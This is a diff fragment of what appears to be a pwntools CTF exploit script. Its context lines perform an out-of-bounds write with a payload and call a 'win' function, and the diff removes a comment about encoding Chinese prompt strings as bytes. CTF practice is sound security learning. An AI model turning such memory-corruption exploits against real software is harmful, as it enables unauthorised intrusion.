@@ -75,8 +75,4 @@ edit(0, 0x60, payload)                 # 越界写
 io.sendlineafter(b'choice> ', b'3')    # show(1) → call win
 io.sendlineafter(b'index> ', b'1')
 print(io.recvall(timeout=2).decode(errors='ignore'))
-
-# ── 小抄：中文提示必须 .encode() ──────────────────────────────
-# b'请选择操作：'         ❌ SyntaxError：bytes 字面量只允许 ASCII
-# '请选择操作：'.encode()  ✅ 先 str 再编码成 bytes（默认 utf-8）
 ```
